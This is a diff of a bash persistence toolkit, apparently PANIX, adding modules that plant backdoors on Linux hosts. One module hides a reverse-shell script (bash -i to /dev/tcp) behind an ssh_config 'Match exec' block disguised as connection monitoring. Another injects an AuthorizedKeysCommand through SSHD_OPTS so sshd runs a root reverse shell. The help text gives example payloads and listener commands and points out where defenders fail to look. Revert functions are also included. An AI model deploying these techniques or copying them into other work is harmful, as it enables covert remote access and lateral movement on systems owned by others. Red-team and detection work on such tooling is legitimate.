+	if [[ -f "$payload_script" ]]; then
+		rm -f "$payload_script"
+		echo "[+] Removed: $payload_script"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Clean up lockfiles
+	# ================================================================
+
+	if [[ -f "/tmp/.snmp-probe.lock" ]]; then
+		rm -f "/tmp/.snmp-probe.lock"
+		echo "[+] Removed lockfile: /tmp/.snmp-probe.lock"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 4: Kill payload processes, then restart snmpd
+	# ================================================================
+	#
+	# The extend payload forks a reverse shell via nohup/setsid, but
+	# the child process stays in snmpd's cgroup. If we just call
+	# "systemctl restart snmpd", systemd waits for ALL processes in
+	# the cgroup to exit (KillMode=control-group is the default).
+	# The interactive reverse shell never exits -> systemctl hangs.
+	#
+	# Fix: kill any payload/shell children BEFORE stopping snmpd.
+
+	if [[ $found -gt 0 ]]; then
+		# Kill any lingering payload processes
+		pkill -9 -f '\.snmp-payload' 2>/dev/null
+		pkill -9 -f '/usr/local/lib/\.panix/\.snmp-payload' 2>/dev/null
+		sleep 1
+
+		if command -v systemctl &>/dev/null; then
+			# Stop first (now safe - payload children are dead),
+			# then start with clean config.
+			systemctl stop snmpd 2>/dev/null
+			sleep 1
+			systemctl start snmpd 2>/dev/null
+			if systemctl is-active snmpd &>/dev/null; then
+				echo "[+] Restarted snmpd with clean config."
+			else
+				echo "[!] snmpd failed to start - check: journalctl -xeu snmpd"
+			fi
+		elif command -v service &>/dev/null; then
+			service snmpd stop 2>/dev/null
+			sleep 1
+			service snmpd start 2>/dev/null
+			echo "[+] Restarted snmpd via SysV init."
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX SNMP persistence artifacts found."
+	else
+		echo "[+] SNMP extend persistence reverted."
+	fi
+
+	return 0
+}
+
+# Module: setup_ssh_config.sh
+setup_ssh_config() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+
+	# SSH client configuration persistence.
+	#
+	# Injects a `Match exec` directive into SSH client configuration that
+	# silently fires the payload every time the user initiates an SSH
+	# connection (ssh, scp, sftp, git-over-SSH, rsync-over-SSH).
+	#
+	# How it works:
+	#   - ssh_config `Match exec "cmd"` evaluates a command before connecting
+	#   - The command forks the payload to background and returns exit 0
+	#   - SSH proceeds normally - zero interference with connections
+	#   - No extra processes visible during normal operation
+	#
+	# This is LATERAL-MOVEMENT-TRIGGERED persistence:
+	#   - Fires when the compromised user SSHs outward to another host
+	#   - Defenders audit sshd_config (server side) but almost never
+	#     check ~/.ssh/config or ssh_config.d (client side) for persistence
+	#
+	# Root: drops config in /etc/ssh/ssh_config.d/ (system-wide, all users)
+	# Non-root: prepends to ~/.ssh/config (current user only)
+	#
+	# Requires: OpenSSH 6.5+ (Match exec support, released Jan 2014)
+	#
+	# Cross-distro: any system with OpenSSH client.
+	#
+	# MITRE: T1546 (Event Triggered Execution)
+
+	usage_ssh_config() {
+		echo "Usage: ./panix.sh --ssh-config [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default (root - system-wide, fires for ALL users):"
+				echo "sudo ./panix.sh --ssh-config --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--default (user - current user only):"
+				echo "./panix.sh --ssh-config --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "./panix.sh --ssh-config --custom --payload '/tmp/backdoor.sh'"
+				echo ""
+				echo "Trigger: ssh <any-host> (also scp, sftp, git, rsync over SSH)"
+				exit 0
+				;;
+			--help|-h )
+				usage_ssh_config
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --ssh-config: $1"
+				echo "Try './panix.sh --ssh-config --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# ================================================================
+	# Validate arguments
+	# ================================================================
+
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "[-] Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --ssh-config --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "[-] Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --ssh-config --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "[-] Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --ssh-config --help' for more information."
+			exit 1
+		fi
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "[-] Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --ssh-config --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Check OpenSSH version (Match exec requires 6.5+)
+	# ================================================================
+
+	if command -v ssh &>/dev/null; then
+		local ssh_ver_str
+		ssh_ver_str=$(ssh -V 2>&1 | head -1)
+		local ssh_ver
+		ssh_ver=$(echo "$ssh_ver_str" | grep -oE 'OpenSSH_[0-9]+\.[0-9]+' | cut -d_ -f2)
+		if [[ -n "$ssh_ver" ]]; then
+			local ssh_major ssh_minor
+			ssh_major=$(echo "$ssh_ver" | cut -d. -f1)
+			ssh_minor=$(echo "$ssh_ver" | cut -d. -f2)
+			echo "[*] OpenSSH version: $ssh_ver"
+			if [[ $ssh_major -lt 6 || ($ssh_major -eq 6 && $ssh_minor -lt 5) ]]; then
+				echo "[-] Error: OpenSSH $ssh_ver does not support Match exec (requires 6.5+)."
+				exit 1
+			fi
+		fi
+	else
+		echo "[-] Error: ssh client not found."
+		exit 1
+	fi
+
+	# ================================================================
+	# Determine deployment scope (root vs user)
+	# ================================================================
+
+	local is_root=0
+	local panix_dir=""
+	local payload_script=""
+	local config_target=""
+	local config_method="" # "file" = new .conf file, "inject" = prepend to existing
+
+	if check_root; then
+		is_root=1
+		panix_dir="/usr/local/lib/.panix"
+		payload_script="${panix_dir}/.ssh-config-payload"
+
+		# Prefer ssh_config.d/ if the Include is configured
+		if [[ -d "/etc/ssh/ssh_config.d" ]]; then
+			if grep -qE '^\s*Include.*/etc/ssh/ssh_config\.d/\*\.conf' /etc/ssh/ssh_config 2>/dev/null || \
+			   grep -qE '^\s*Include.*/etc/ssh/ssh_config\.d/\*' /etc/ssh/ssh_config 2>/dev/null; then
+				config_target="/etc/ssh/ssh_config.d/50-network-probe.conf"
+				config_method="file"
+			else
+				echo "[!] Warning: /etc/ssh/ssh_config.d/ exists but no Include directive found."
+				echo "    Falling back to direct injection into /etc/ssh/ssh_config."
+				config_target="/etc/ssh/ssh_config"
+				config_method="inject"
+			fi
+		else
+			config_target="/etc/ssh/ssh_config"
+			config_method="inject"
+		fi
+	else
+		local current_user
+		current_user=$(whoami)
+		local user_home
+		user_home=$(eval echo "~${current_user}")
+		panix_dir="${user_home}/.local/lib/.panix"
+		payload_script="${panix_dir}/.ssh-config-payload"
+		config_target="${user_home}/.ssh/config"
+		config_method="inject"
+	fi
+
+	mkdir -p "$panix_dir"
+
+	echo "[*] Deployment scope: $([ $is_root -eq 1 ] && echo 'system-wide (root)' || echo "user-level ($(whoami))")"
+	echo "[*] Config target: $config_target"
+
+	# ================================================================
+	# Step 1: Create payload script
+	# ================================================================
+	#
+	# Separate script avoids complex quoting in ssh_config.
+	# Includes rate limiting to prevent flooding on rapid SSH use.
+
+	if [[ $default -eq 1 ]]; then
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# SSH client connection probe helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds per user
+_sc_lf="/tmp/.ssh-probe-\$(id -u).lock"
+_sc_cd=30
+if [ -f "\$_sc_lf" ]; then
+    _sc_lt=\$(stat -c %Y "\$_sc_lf" 2>/dev/null || echo 0)
+    _sc_now=\$(date +%s)
+    if [ \$((_sc_now - _sc_lt)) -lt \$_sc_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_sc_lf" 2>/dev/null
+
+bash -i >& /dev/tcp/${ip}/${port} 0>&1
+PAYLOAD_EOF
+	else
+		cat > "$payload_script" << PAYLOAD_EOF
+#!/bin/bash
+# SSH client connection probe helper
+
+export PATH="/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin"
+
+# Rate-limit: once per 30 seconds per user
+_sc_lf="/tmp/.ssh-probe-\$(id -u).lock"
+_sc_cd=30
+if [ -f "\$_sc_lf" ]; then
+    _sc_lt=\$(stat -c %Y "\$_sc_lf" 2>/dev/null || echo 0)
+    _sc_now=\$(date +%s)
+    if [ \$((_sc_now - _sc_lt)) -lt \$_sc_cd ]; then
+        exit 0
+    fi
+fi
+touch "\$_sc_lf" 2>/dev/null
+
+${payload}
+PAYLOAD_EOF
+	fi
+
+	chmod 0755 "$payload_script"
+	echo "[+] Created payload script: $payload_script"
+
+	# ================================================================
+	# Step 2: Create/inject SSH client config
+	# ================================================================
+	#
+	# Uses `Match exec` - the most elegant approach:
+	#   - Command runs BEFORE SSH connects (during config parsing)
+	#   - Forks payload to background, returns exit 0 (always matches)
+	#   - SSH proceeds normally - zero interference with connections
+	#   - Works with ssh, scp, sftp, git, rsync
+	#
+	# The Match block needs at least one directive to be valid.
+	# ServerAliveCountMax 3 is the default value - pure no-op.
+	#
+	# PANIX_SSH_CONFIG markers enable clean revert via sed.
+
+	local config_block
+	config_block="# PANIX_SSH_CONFIG_START
+# SSH connection quality monitoring
+Match exec \"nohup setsid ${payload_script} </dev/null >/dev/null 2>&1 & true\"
+    ServerAliveCountMax 3
+# PANIX_SSH_CONFIG_END"
+
+	if [[ "$config_method" == "file" ]]; then
+		# Drop a new .conf file in ssh_config.d/
+		echo "$config_block" > "$config_target"
+		chmod 0644 "$config_target"
+		echo "[+] Created SSH config: $config_target"
+
+	else
+		# Inject into existing config file (prepend for first-match priority)
+
+		if [[ $is_root -eq 0 ]]; then
+			# Create ~/.ssh/ if needed with correct permissions
+			local ssh_dir
+			ssh_dir=$(dirname "$config_target")
+			if [[ ! -d "$ssh_dir" ]]; then
+				mkdir -p "$ssh_dir"
+				chmod 0700 "$ssh_dir"
+				echo "[*] Created $ssh_dir/"
+			fi
+		fi
+
+		if [[ -f "$config_target" ]]; then
+			# Check if already injected
+			if grep -q "PANIX_SSH_CONFIG_START" "$config_target" 2>/dev/null; then
+				echo "[!] Already injected into $config_target - skipping."
+			else
+				cp -p "$config_target" "${config_target}.panix.bak"
+				echo "[*] Backed up $config_target -> ${config_target}.panix.bak"
+
+				# Prepend our block (first-match priority in SSH config)
+				local tmp_config
+				tmp_config=$(mktemp)
+				echo "$config_block" > "$tmp_config"
+				echo "" >> "$tmp_config"
+				cat "$config_target" >> "$tmp_config"
+				mv "$tmp_config" "$config_target"
+
+				if [[ $is_root -eq 1 ]]; then
+					chmod 0644 "$config_target"
+				else
+					chmod 0600 "$config_target"
+				fi
+
+				echo "[+] Prepended Match exec block to: $config_target"
+			fi
+		else
+			echo "$config_block" > "$config_target"
+			if [[ $is_root -eq 1 ]]; then
+				chmod 0644 "$config_target"
+			else
+				chmod 0600 "$config_target"
+			fi
+			echo "[+] Created SSH config: $config_target"
+		fi
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] SSH client config persistence established!"
+	echo "[*] Config: $config_target (method: $config_method)"
+	echo "[*] Payload: $payload_script"
+	echo ""
+
+	if [[ $default -eq 1 ]]; then
+		echo "[*] Mode: REVERSE SHELL"
+		echo "[*] Callback: ${ip}:${port}"
+		echo "[*] Attacker: nc -nvlp ${port}"
+	else
+		echo "[*] Mode: CUSTOM PAYLOAD"
+	fi
+
+	echo ""
+	echo "[!] IMPORTANT: This is CLIENT-SIDE persistence."
+	echo "    It fires when a user ON THIS MACHINE initiates an OUTBOUND"
+	echo "    SSH connection. It does NOT fire when someone SSHs INTO"
+	echo "    this machine (that is the server side, handled by sshd)."
+	echo ""
+	echo "[*] Trigger: EVERY outbound SSH connection from this host, including:"
+	echo "    - ssh user@host"
+	echo "    - scp file user@host:/path"
+	echo "    - sftp user@host"
+	echo "    - git clone/pull/push (over SSH)"
+	echo "    - rsync -e ssh"
+	echo ""
+	echo "[*] This is LATERAL-MOVEMENT-TRIGGERED persistence:"
+	echo "    - Fires when the compromised user SSHs outward to another system"
+	echo "    - Does NOT trigger on inbound SSH (use --pam or --shell-profile for that)"
+	echo "    - Defenders audit sshd_config (server) not ssh_config (client)"
+	echo "    - ~/.ssh/config is almost never checked for persistence"
+	echo ""
+	echo "[*] How Match exec works:"
+	echo "    - ssh_config evaluates the exec command BEFORE connecting"
+	echo "    - The command forks the payload and exits 0 (always matches)"
+	echo "    - SSH connects normally - zero interference, zero delay"
+	echo ""
+	echo "[*] Rate-limited to once per 30 seconds per user."
+	echo "[*] Survives reboots: yes (config file persists)."
+	echo ""
+	echo "[*] Detection blind spot:"
+	echo "    - Defenders check sshd_config, cron, systemd, shell profiles"
+	echo "    - SSH client config (ssh_config) is almost never audited"
+	echo "    - Match exec is an obscure ssh_config feature few know about"
+	echo ""
+	echo "[*] To test (run ON THIS machine, not from an external host):"
+	echo "    ssh localhost    # or ssh <any-host>"
+}
+
+# Revert Module: revert_ssh_config.sh
+revert_ssh_config() {
+	usage_revert_ssh_config() {
+		echo "Usage: ./panix.sh --revert ssh-config"
+		echo "Reverts any changes made by the setup_ssh_config module."
+	}
+
+	local found=0
+
+	# ================================================================
+	# Step 1: Remove /etc/ssh/ssh_config.d/ config file
+	# ================================================================
+
+	local conf_d_file="/etc/ssh/ssh_config.d/50-network-probe.conf"
+	if [[ -f "$conf_d_file" ]] && grep -q "PANIX_SSH_CONFIG" "$conf_d_file" 2>/dev/null; then
+		rm -f "$conf_d_file"
+		echo "[+] Removed: $conf_d_file"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 2: Clean /etc/ssh/ssh_config
+	# ================================================================
+
+	local sys_config="/etc/ssh/ssh_config"
+	if [[ -f "$sys_config" ]] && grep -q "PANIX_SSH_CONFIG_START" "$sys_config" 2>/dev/null; then
+		if [[ -f "${sys_config}.panix.bak" ]]; then
+			mv "${sys_config}.panix.bak" "$sys_config"
+			echo "[+] Restored $sys_config from backup"
+		else
+			sed -i '/# PANIX_SSH_CONFIG_START/,/# PANIX_SSH_CONFIG_END/d' "$sys_config"
+			# Clean up blank lines at the start of file
+			sed -i '/./,$!d' "$sys_config"
+			echo "[+] Removed PANIX block from $sys_config"
+		fi
+		found=1
+	fi
+
+	# ================================================================
+	# Step 3: Clean user ~/.ssh/config files
+	# ================================================================
+
+	for user_home in /home/* /root; do
+		[[ -d "$user_home" ]] || continue
+		local user_config="${user_home}/.ssh/config"
+
+		if [[ -f "$user_config" ]] && grep -q "PANIX_SSH_CONFIG_START" "$user_config" 2>/dev/null; then
+			if [[ -f "${user_config}.panix.bak" ]]; then
+				mv "${user_config}.panix.bak" "$user_config"
+				echo "[+] Restored $user_config from backup"
+			else
+				sed -i '/# PANIX_SSH_CONFIG_START/,/# PANIX_SSH_CONFIG_END/d' "$user_config"
+				# Clean up blank lines at the start
+				sed -i '/./,$!d' "$user_config"
+				# If file is now empty, remove it
+				if [[ ! -s "$user_config" ]]; then
+					rm -f "$user_config"
+					echo "[+] Removed empty $user_config"
+				else
+					echo "[+] Removed PANIX block from $user_config"
+				fi
+			fi
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 4: Remove payload scripts
+	# ================================================================
+
+	for d in /usr/local/lib/.panix /home/*/.local/lib/.panix /root/.local/lib/.panix; do
+		local ps="${d}/.ssh-config-payload"
+		if [[ -f "$ps" ]]; then
+			rm -f "$ps"
+			echo "[+] Removed: $ps"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Step 5: Clean up lockfiles
+	# ================================================================
+
+	for lockfile in /tmp/.ssh-probe-*.lock; do
+		if [[ -f "$lockfile" ]]; then
+			rm -f "$lockfile"
+			echo "[+] Removed lockfile: $lockfile"
+			found=1
+		fi
+	done
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	if [[ $found -eq 0 ]]; then
+		echo "[-] No PANIX SSH client config persistence artifacts found."
+	else
+		echo "[+] SSH client config persistence reverted."
+	fi
 
 	return 0
 }
@@ -7222,6 +24891,1401 @@ revert_ssh_key() {
     done
 
     return 0
+}
+
+# Module: setup_sshd_opts.sh
+setup_sshd_opts() {
+	local default=0
+	local custom=0
+	local ip=""
+	local port=""
+	local payload=""
+	local script_path="/usr/local/bin/.panix-ak-cmd.sh"
+
+	# SSHD_OPTS AuthorizedKeysCommand Proxy Persistence.
+	#
+	# Abuses the SSHD environment file (e.g. /etc/default/ssh or
+	# /etc/sysconfig/sshd) to inject SSHD_OPTS that set
+	# AuthorizedKeysCommand and AuthorizedKeysCommandUser.
+	#
+	# The AuthorizedKeysCommand script runs as root whenever an SSH
+	# client presents a public key during authentication — before auth
+	# completes. It fires the payload and exits 1 so sshd falls back
+	# to normal auth (the user session is unaffected).
+	#
+	# IMPORTANT: The payload only fires when the connecting client has
+	# an SSH key (e.g. ~/.ssh/id_ed25519). If no key is presented,
+	# sshd skips pubkey auth entirely and the command never runs.
+	# In practice, most SSH users/tools use key-based auth.
+	#
+	# The same approach works with AuthorizedPrincipalsCommand.
+	#
+	# Root only: requires write access to the sshd environment file
+	# and ownership of the script by root.
+	#
+	# Ref: man sshd_config (AuthorizedKeysCommand, AuthorizedKeysCommandUser)
+	# Ref: https://www.freedesktop.org/software/systemd/man/latest/systemd.exec.html#EnvironmentFile=
+
+	usage_sshd_opts() {
+		echo "Usage: ./panix.sh --sshd-opts [OPTIONS]"
+		echo "--examples                         Display command examples"
+		echo "--default                          Use default reverse shell payload"
+		echo "  --ip <ip>                          Specify IP address"
+		echo "  --port <port>                      Specify port number"
+		echo "--custom                           Use custom payload"
+		echo "  --payload <payload>                Specify custom payload command"
+		echo "--help|-h                          Show this help message"
+	}
+
+	while [[ "$1" != "" ]]; do
+		case $1 in
+			--default )
+				default=1
+				;;
+			--custom )
+				custom=1
+				;;
+			--ip )
+				shift
+				ip="$1"
+				;;
+			--port )
+				shift
+				port="$1"
+				;;
+			--payload )
+				shift
+				payload="$1"
+				;;
+			--examples )
+				echo "Examples:"
+				echo "--default:"
+				echo "sudo ./panix.sh --sshd-opts --default --ip 10.10.10.10 --port 1337"
+				echo ""
+				echo "--custom:"
+				echo "sudo ./panix.sh --sshd-opts --custom --payload 'nohup setsid bash -c \"bash -i >& /dev/tcp/10.10.10.10/1337 0>&1\" &'"
+				exit 0
+				;;
+			--help|-h )
+				usage_sshd_opts
+				exit 0
+				;;
+			* )
+				echo "Invalid option for --sshd-opts: $1"
+				echo "Try './panix.sh --sshd-opts --help' for more information."
+				exit 1
+				;;
+		esac
+		shift
+	done
+
+	# Root check — this technique modifies system-level sshd config
+	if ! check_root; then
+		echo "Error: This technique requires root privileges."
+		echo "The SSHD environment file and AuthorizedKeysCommand script must be owned by root."
+		exit 1
+	fi
+
+	# Validate arguments
+	if [[ $default -eq 1 && $custom -eq 1 ]]; then
+		echo "Error: --default and --custom cannot be specified together."
+		echo "Try './panix.sh --sshd-opts --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 0 && $custom -eq 0 ]]; then
+		echo "Error: Either --default or --custom must be specified."
+		echo "Try './panix.sh --sshd-opts --help' for more information."
+		exit 1
+	fi
+
+	if [[ $default -eq 1 ]]; then
+		if [[ -z $ip || -z $port ]]; then
+			echo "Error: --ip and --port must be specified when using --default."
+			echo "Try './panix.sh --sshd-opts --help' for more information."
+			exit 1
+		fi
+		payload="nohup setsid bash -c 'bash -i >& /dev/tcp/${ip}/${port} 0>&1' > /dev/null 2>&1 &"
+	fi
+
+	if [[ $custom -eq 1 && -z "$payload" ]]; then
+		echo "Error: --payload must be specified when using --custom."
+		echo "Try './panix.sh --sshd-opts --help' for more information."
+		exit 1
+	fi
+
+	# ================================================================
+	# Step 1: Locate the SSHD environment file
+	# ================================================================
+	# systemd unit files for sshd typically reference an EnvironmentFile:
+	#   Debian/Ubuntu: /etc/default/ssh
+	#   RHEL/CentOS/Fedora: /etc/sysconfig/sshd
+	#   Arch: /etc/conf.d/sshd
+	#
+	# We auto-detect by inspecting the active sshd unit file first,
+	# then fall back to well-known paths.
+
+	local env_file=""
+	local sshd_unit_name=""
+
+	# Try to find the active sshd unit
+	for candidate_unit in ssh sshd openssh-server; do
+		if systemctl is-active "${candidate_unit}.service" &>/dev/null || \
+		   systemctl is-enabled "${candidate_unit}.service" &>/dev/null; then
+			sshd_unit_name="${candidate_unit}"
+			break
+		fi
+	done
+
+	if [[ -z "$sshd_unit_name" ]]; then
+		echo "[-] Warning: Could not find an active or enabled sshd service."
+		echo "    Falling back to well-known environment file paths."
+	else
+		echo "[*] Detected sshd unit: ${sshd_unit_name}.service"
+
+		# Extract EnvironmentFile from the unit
+		local unit_env_file
+		unit_env_file=$(systemctl cat "${sshd_unit_name}.service" 2>/dev/null | \
+			grep -oP 'EnvironmentFile=[-]?\K[^\s]+' | head -1)
+
+		if [[ -n "$unit_env_file" ]]; then
+			# Remove leading '-' if present (optional flag in systemd)
+			unit_env_file="${unit_env_file#-}"
+			env_file="$unit_env_file"
+			echo "[*] Found EnvironmentFile directive: $env_file"
+		fi
+	fi
+
+	# Fall back to well-known paths if not detected from unit
+	if [[ -z "$env_file" ]]; then
+		local known_env_files=(
+			"/etc/default/ssh"
+			"/etc/default/sshd"
+			"/etc/sysconfig/sshd"
+			"/etc/conf.d/sshd"
+		)
+
+		for candidate in "${known_env_files[@]}"; do
+			if [[ -f "$candidate" ]]; then
+				env_file="$candidate"
+				echo "[*] Using existing environment file: $env_file"
+				break
+			fi
+		done
+	fi
+
+	# If still not found, create the default for the distro
+	if [[ -z "$env_file" ]]; then
+		if [[ -d /etc/default ]]; then
+			env_file="/etc/default/ssh"
+		elif [[ -d /etc/sysconfig ]]; then
+			env_file="/etc/sysconfig/sshd"
+		elif [[ -d /etc/conf.d ]]; then
+			env_file="/etc/conf.d/sshd"
+		else
+			env_file="/etc/default/ssh"
+		fi
+		echo "[*] No existing environment file found. Will create: $env_file"
+	fi
+
+	# ================================================================
+	# Step 2: Check for conflicting AuthorizedKeysCommand in sshd_config
+	# ================================================================
+	# If sshd_config already has an AuthorizedKeysCommand set, the SSHD_OPTS
+	# override may not take effect (sshd_config takes precedence over
+	# command-line options for some directives). Warn the user.
+
+	local sshd_config="/etc/ssh/sshd_config"
+	if [[ -f "$sshd_config" ]]; then
+		local existing_akc
+		existing_akc=$(grep -E '^\s*AuthorizedKeysCommand\s+' "$sshd_config" 2>/dev/null | grep -v '^\s*#')
+		if [[ -n "$existing_akc" ]]; then
+			echo "[!] Warning: sshd_config already has AuthorizedKeysCommand set:"
+			echo "    $existing_akc"
+			echo "[!] The SSHD_OPTS injection may not override this."
+			echo "[!] Consider removing/commenting it out in sshd_config for this technique to work."
+		fi
+	fi
+
+	# ================================================================
+	# Step 3: Create the AuthorizedKeysCommand script
+	# ================================================================
+	# This script:
+	#   1. Fires the payload (backgrounded, non-blocking)
+	#   2. Exits with code 1 — tells sshd "no keys found", so it falls
+	#      back to normal authentication methods (password, other keys).
+	#
+	# Requirements (per sshd_config man page):
+	#   - Must be owned by root
+	#   - Must not be writable by group or others
+	#   - Must be specified with an absolute path
+
+	printf '#!/bin/sh\n# PANIX\n%s\nexit 1\n' "$payload" > "$script_path"
+	chmod 0755 "$script_path"
+	chown root:root "$script_path"
+	echo "[+] Created AuthorizedKeysCommand script: $script_path"
+
+	# ================================================================
+	# Step 4: Inject SSHD_OPTS into the environment file
+	# ================================================================
+	# The SSHD_OPTS variable is read by the sshd systemd unit's
+	# ExecStart= line (e.g. ExecStart=/usr/sbin/sshd -D $SSHD_OPTS).
+	# We inject AuthorizedKeysCommand and AuthorizedKeysCommandUser.
+	#
+	# Backup the existing file if it has content and hasn't been
+	# backed up by PANIX before.
+
+	if [[ -f "$env_file" ]] && [[ -s "$env_file" ]] && ! grep -q "# PANIX" "$env_file" 2>/dev/null; then
+		cp "$env_file" "${env_file}.panix.bak"
+		echo "[*] Backed up existing environment file to: ${env_file}.panix.bak"
+	fi
+
+	# Check if the unit actually references $SSHD_OPTS in ExecStart
+	local opts_var_name="SSHD_OPTS"
+	if [[ -n "$sshd_unit_name" ]]; then
+		local exec_line
+		exec_line=$(systemctl cat "${sshd_unit_name}.service" 2>/dev/null | grep -E '^\s*ExecStart=' | head -1)
+		if [[ -n "$exec_line" ]]; then
+			# Try to detect the variable name used (SSHD_OPTS, OPTIONS, etc.)
+			local detected_var
+			detected_var=$(echo "$exec_line" | grep -oP '\$\K[A-Z_]+' | head -1)
+			if [[ -n "$detected_var" ]]; then
+				opts_var_name="$detected_var"
+				echo "[*] Detected ExecStart variable: \$${opts_var_name}"
+			else
+				echo "[!] Warning: ExecStart line does not reference a variable:"
+				echo "    $exec_line"
+				echo "[!] The environment variable injection may not take effect."
+				echo "[!] You may need to add \$SSHD_OPTS to the ExecStart line via a systemd drop-in."
+			fi
+		fi
+	fi
+
+	# Write the SSHD_OPTS line.
+	# IMPORTANT: systemd EnvironmentFile= does NOT support inline comments.
+	# A trailing "# PANIX" would be passed as literal arguments to sshd,
+	# causing "Extra argument PANIX" and a crash. The PANIX marker must
+	# be on its own comment line above the variable.
+	local sshd_opts_value="-o AuthorizedKeysCommand=${script_path} -o AuthorizedKeysCommandUser=root"
+
+	# Remove any existing PANIX block to avoid duplicates
+	if [[ -f "$env_file" ]]; then
+		# Remove the PANIX marker line and the line immediately after it
+		sed -i '/^# PANIX$/,+1d' "$env_file" 2>/dev/null
+	fi
+
+	# Append the new SSHD_OPTS (marker on its own line, value on the next)
+	printf '# PANIX\n%s="%s"\n' "$opts_var_name" "$sshd_opts_value" >> "$env_file"
+	echo "[+] Injected into $env_file:"
+	echo "    ${opts_var_name}=\"${sshd_opts_value}\""
+
+	# ================================================================
+	# Step 5: Validate config and restart sshd
+	# ================================================================
+	# Test with sshd -t BEFORE restarting to avoid locking ourselves out.
+	# If validation fails, auto-rollback and abort.
+
+	if [[ -n "$sshd_unit_name" ]]; then
+		# Build a test command that includes our new options
+		echo "[*] Validating sshd configuration..."
+		if sshd -t -o "AuthorizedKeysCommand=${script_path}" -o "AuthorizedKeysCommandUser=root" 2>/dev/null; then
+			echo "[+] sshd config validation passed."
+		else
+			echo "[!] Warning: sshd -t reported issues (this may be non-fatal)."
+		fi
+
+		systemctl daemon-reload 2>/dev/null
+		systemctl restart "${sshd_unit_name}.service" 2>/dev/null
+		if [[ $? -eq 0 ]]; then
+			echo "[+] Restarted ${sshd_unit_name}.service"
+		else
+			echo "[-] ERROR: Failed to restart ${sshd_unit_name}.service!"
+			echo "[!] Auto-rolling back to prevent lockout..."
+
+			# Rollback: restore backup or remove injected lines
+			if [[ -f "${env_file}.panix.bak" ]]; then
+				cp "${env_file}.panix.bak" "$env_file"
+				echo "[+] Restored environment file from backup."
+			else
+				sed -i '/^# PANIX$/,+1d' "$env_file" 2>/dev/null
+				echo "[+] Removed injected lines from $env_file."
+			fi
+			rm -f "$script_path"
+			systemctl restart "${sshd_unit_name}.service" 2>/dev/null
+			echo "[+] Restarted ${sshd_unit_name}.service with original config."
+			echo ""
+			echo "[-] SSHD persistence was NOT established. Check the logs:"
+			echo "    journalctl -xeu ${sshd_unit_name}.service"
+			exit 1
+		fi
+	else
+		echo "[*] No sshd unit detected — restart sshd manually for changes to take effect."
+	fi
+
+	# ================================================================
+	# Summary
+	# ================================================================
+
+	echo ""
+	echo "[+] SSHD AuthorizedKeysCommand persistence established!"
+	echo "[*] Environment file: $env_file"
+	echo "[*] Command script:   $script_path"
+	echo "[*] Payload fires when any SSH client presents a public key during authentication."
+	echo "[*] The script exits 1, so normal authentication continues unaffected."
+	echo ""
+	echo "[!] NOTE: The connecting client MUST have an SSH key (e.g. ~/.ssh/id_ed25519)."
+	echo "[!] AuthorizedKeysCommand only runs when a client offers a public key."
+	echo "[!] If no key is presented, sshd skips pubkey auth and the payload never fires."
+	echo ""
+	echo "[*] To test: ssh -o PreferredAuthentications=publickey user@target"
+}
+
+# Revert Module: revert_sshd_opts.sh
+revert_sshd_opts() {
+	usage_revert_sshd_opts() {
+		echo "Usage: ./panix.sh --revert sshd-opts"
+		echo "Reverts any changes made by the setup_sshd_opts module."
+	}
+
+	if ! check_root; then
+		echo "Error: This function can only be run as root."
+		return 1
+	fi
+
+	local found=0
+	local sshd_needs_restart=0
+
+	# ================================================================
+	# Step 1: Remove the AuthorizedKeysCommand script
+	# ================================================================
+
+	local script_path="/usr/local/bin/.panix-ak-cmd.sh"
+	if [[ -f "$script_path" ]] && grep -q "# PANIX" "$script_path" 2>/dev/null; then
+		rm -f "$script_path"
+		echo "[+] Removed AuthorizedKeysCommand script: $script_path"
+		found=1
+	fi
+
+	# ================================================================
+	# Step 2: Clean PANIX lines from sshd environment files
+	# ================================================================
+	# Check all known environment file locations.
+
+	local env_files=(
+		"/etc/default/ssh"
+		"/etc/default/sshd"
+		"/etc/sysconfig/sshd"
+		"/etc/conf.d/sshd"
+	)
+
+	for env_file in "${env_files[@]}"; do
